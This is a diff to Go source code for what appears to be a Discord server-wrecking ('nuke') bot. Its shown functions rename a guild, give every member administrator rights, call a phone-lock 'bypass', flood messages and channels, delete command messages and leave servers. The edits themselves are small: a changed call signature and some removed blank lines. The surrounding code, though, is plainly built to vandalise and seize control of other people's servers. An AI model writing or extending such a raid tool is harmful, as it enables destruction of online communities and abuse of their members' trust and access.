@@ -169,7 +169,7 @@ func RuinSettings(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.Wai
 	s.ChannelMessageDelete(m.ChannelID, m.ID)
 
 	creating.GuildRename(s, m)
-	bypass.PhoneLock(m)
+	bypass.PhoneLock(s, m)
 
 	creating.GiveEveryoneAdmin(s, m)
 	guild, _ := s.Guild(m.GuildID)
@@ -249,7 +249,6 @@ func FloodMessages(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.Wa
 	)
 	guild, _ := s.Guild(m.GuildID)
 	fmt.Printf("Finished .flood_messages test sequence on %s (%v) @ %v\n", guild.Name, m.GuildID, time.Now().Format("01-02-2006 15:05"))
-
 }
 
 func FloodChannels(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.WaitGroup) {
@@ -266,7 +265,6 @@ func FloodChannels(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.Wa
 	s.ChannelMessageDelete(m.ChannelID, m.ID)
 
 	CHANNEL_NAME := env_helper.Env.CHANNEL_NAME
-
 	CHANNELS_SPAM_CT := env_helper.Env.CHANNELS_SPAM_CT
 
 	createChannel := func() {
@@ -290,7 +288,6 @@ func FloodChannels(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.Wa
 	wg.Wait()
 	guild, _ := s.Guild(m.GuildID)
 	fmt.Printf("Finished .flood_channels test sequence on %s (%v) @ %v\n", guild.Name, m.GuildID, time.Now().Format("01-02-2006 15:05"))
-
 }
 
 func LeaveEveryServer(s *discordgo.Session, m *discordgo.MessageCreate) {
